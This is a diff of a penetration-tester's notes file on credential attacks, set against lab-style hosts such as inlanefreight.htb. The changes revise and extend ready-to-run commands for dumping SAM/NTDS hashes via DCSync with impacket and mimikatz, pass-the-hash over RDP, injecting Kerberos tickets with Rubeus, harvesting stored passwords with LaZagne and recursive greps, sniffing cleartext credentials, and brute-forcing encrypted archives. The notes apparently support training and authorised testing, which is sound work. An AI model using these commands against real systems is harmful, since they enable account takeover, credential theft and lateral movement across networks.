@@ -6,6 +6,8 @@
 
 Extract, capture, and crack credentials from Windows and Linux systems. Windows: SAM/LSASS/NTDS.dit hash extraction, Pass-the-Hash (PTH), Pass-the-Ticket (PTT). Linux: harvesting from configs, history, and memory. Network captures for cleartext creds. Offline cracking with hashcat and john. Pairs with [[Login Brute Forcing]], [[Windows Priv Esc]], [[Pivoting, Tunneling & Port Forwarding]].
 
+> [!note] **macOS** credential attacks aren't covered in this note yet. Start from: login Keychain loot → [[Tools/Credential Dumping/chainbreaker|chainbreaker]] (crack the Keychain password with hashcat `-m 23100`); Kerberos from a domain-joined Mac → [[Tools/AD/Bifrost|Bifrost]]; [[Tools/Credential Dumping/LaZagne|LaZagne]] also has a macOS build.
+
 > [!note] Protocol reference — how NTLM challenge-response works, and *why* hash-dumping / PtH / Net-NTLMv2 capture / relay are possible: [[Standards & Protocols/NTLM|NTLM]].
 
 ---
@@ -135,7 +137,7 @@ move C:\security.save \\10.10.14.x\CompData\
 impacket-secretsdump -sam sam.save -security security.save -system system.save LOCAL
 ```
 
-Output format: `uid:rid:lmhash:nthash`
+Output format: `user:rid:lmhash:nthash:::`
 
 ---
 
@@ -303,6 +305,9 @@ impacket-secretsdump -just-dc-user krbtgt inlanefreight.htb/user:'Pass'@172.16.5
 impacket-secretsdump -just-dc-ntlm      inlanefreight.htb/user:'Pass'@172.16.5.5     # every account's NTLM
 impacket-secretsdump -just-dc           inlanefreight.htb/user:'Pass'@172.16.5.5     # NTLM + Kerberos keys + cleartext
 impacket-secretsdump -just-dc-ntlm -hashes :<nthash> inlanefreight.htb/user@172.16.5.5   # pass-the-hash instead of pw
+impacket-secretsdump -just-dc-ntlm -history -pwd-last-set -user-status inlanefreight.htb/user:'Pass'@172.16.5.5
+#   -history: old password hashes too (shows the user's rotation pattern, e.g. Spring2025! → Summer2025!)
+#   -pwd-last-set / -user-status: flag stale passwords and drop disabled accounts before you crack
 
 # Windows — mimikatz (run as a rights-holding user)
 lsadump::dcsync /domain:inlanefreight.htb /user:krbtgt
@@ -394,8 +399,9 @@ findstr /SIM /C:"password" *.txt *.ini *.cfg *.config *.xml *.git *.ps1 *.yml
 ```
 
 ```powershell
-# Recursive search
-Select-String -Path C:\Users\*\Documents\* -Pattern "password|secret|token|key"
+# Recursive search (Select-String -Path alone does NOT recurse; pipe Get-ChildItem -Recurse into it)
+Get-ChildItem C:\Users -Recurse -File -Include *.txt,*.ini,*.config,*.xml,*.ps1 -ErrorAction SilentlyContinue |
+  Select-String -Pattern "password|secret|token|key"
 
 # LaZagne — dump all stored creds
 .\LaZagne.exe all
@@ -408,7 +414,7 @@ Select-String -Path C:\Users\*\Documents\* -Pattern "password|secret|token|key"
 - IT/dev shares → hardcoded creds in scripts
 - `unattend.xml` → plaintext local admin password
 - AD user/computer description fields
-- KeePass databases (`.kdbx`) — crack with hashcat mode `13400`
+- KeePass databases (`.kdbx`): crack with hashcat mode `13400` (KDBX v2/v3) or `34300` (KDBX4), see [[#KeePass]]
 - `pass.txt`, `passwords.docx`, `passwords.xlsx` on shares/SharePoint
 
 ### GPP cpassword (Group Policy Preferences)
@@ -531,7 +537,7 @@ ls -la ~/.gnupg/
 
 ```bash
 # Grep all logs for credential keywords
-for i in $(ls /var/log/* 2>/dev/null); do
+for i in $(find /var/log -type f -readable 2>/dev/null); do   # `ls /var/log/*` breaks on subdirs (prints bare filenames)
   GREP=$(grep -Ei "accepted|session opened|session closed|failure|failed|ssh|password changed|new user|delete user|sudo|COMMAND=|logs" "$i" 2>/dev/null)
   if [[ $GREP ]]; then
     echo -e "\n#### Log file: $i"
@@ -605,6 +611,9 @@ python3 firefox_decrypt.py
 | `0` | Min PW age |
 | `99999` | Max PW age |
 | `7` | Warning period |
+| *(empty)* | Inactivity period (days after expiry before lock) |
+| *(empty)* | Account expiration (days since epoch) |
+| *(empty)* | Reserved |
 
 **Hash prefixes:**
 
@@ -645,7 +654,7 @@ john --show /tmp/unshadowed.hashes
 
 # Extract creds from pcap
 python3 /opt/PCredz/Pcredz -f capture.pcap
-python3 /opt/PCredz/Pcredz -i eth0    # live interface
+sudo python3 /opt/PCredz/Pcredz -i eth0    # live interface (needs root to sniff)
 ```
 
 ---
@@ -699,7 +708,7 @@ reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestric
 xfreerdp3 /v:10.129.201.126 /u:julio /pth:64F12CDDAA88057E06A81B54E73B949B   # FreeRDP 3 (plain `xfreerdp` on older installs)
 ```
 
-> UAC note: `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\LocalAccountTokenFilterPolicy` must be `1` for remote admin via PtH to work for local accounts.
+> UAC note: `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\LocalAccountTokenFilterPolicy` must be `1` for remote admin via PtH to work for local accounts **other than the built-in RID-500 Administrator** (RID 500 works by default unless `FilterAdministratorToken` is `1`). Domain accounts in the local Administrators group aren't affected.
 
 ### Linux — evil-winrm
 
@@ -723,8 +732,8 @@ privilege::debug
 sekurlsa::tickets /export       ← exports .kirbi files
 ```
 
-- Tickets ending `$` = computer accounts
-- Tickets ending `@` = service names
+- Filenames read `[LUID]-…-<user>@<service>-<domain>.kirbi`, e.g. `plaintext@krbtgt-inlanefreight.htb` = plaintext's **TGT** (service `krbtgt`), anything else = a service ticket
+- A `$` at the end of the user part = a **computer account** ticket
 
 ### Dump Tickets — Rubeus
 
@@ -764,8 +773,9 @@ kerberos::ptt "C:\Users\plaintext\Desktop\Mimikatz\[0;6c680]-2-0-40e10000-plaint
 ### PowerShell Remoting with Injected Ticket
 
 ```cmd
-# Create sacrificial process, inject ticket, then PS remote
+# Create sacrificial process (new logon session, so you don't clobber your own tickets)…
 Rubeus.exe createnetonly /program:"C:\Windows\System32\cmd.exe" /show
+# …then, FROM THE NEW WINDOW, request + inject the ticket and PS-remote from there
 Rubeus.exe asktgt /user:john /domain:inlanefreight.htb /aes256:9279bcbd40db957a0ed0d3856b2e67f9bb58e6dc7fc07207d0763ce2713f11dc /ptt
 ```
 
@@ -777,7 +787,9 @@ Enter-PSSession -ComputerName DC01
 
 ## Pass the Ticket — Linux (Kerberos)
 
-Linux AD-joined systems use Kerberos. Tickets stored as **ccache** files in `/tmp`.
+Linux AD-joined systems use Kerberos. MIT krb5's default ticket store is a **ccache** file at `/tmp/krb5cc_<uid>` (SSSD logins add a random suffix).
+
+> [!warning] Not every ccache is a file. Check `default_ccache_name` in `/etc/krb5.conf` and the `Ticket cache:` line of `klist`: **`KEYRING:`** (kernel keyring) and **`KCM:`** (sssd-kcm, the RHEL/Fedora default) live outside the filesystem, so the `/tmp` hunt below finds nothing. You have to act inside that user's session (e.g. `su` to them as root, then `klist`/use the ticket) instead of copying a file.
 
 ### Locate Tickets
 
@@ -897,6 +909,8 @@ for i in $(cat rockyou.txt); do
   openssl enc -aes-256-cbc -d -in GZIP.gzip -k $i 2>/dev/null | tar xz
 done
 ```
+
+> If nothing decrypts, match the options used at encryption time: OpenSSL < 1.1.0 derived the key with **MD5** (add `-md md5`), and files made with `-pbkdf2` need `-pbkdf2` too. A wrong guess fails silently, exactly like a wrong password.
 
 ### BitLocker (VHD/VHDx)
 
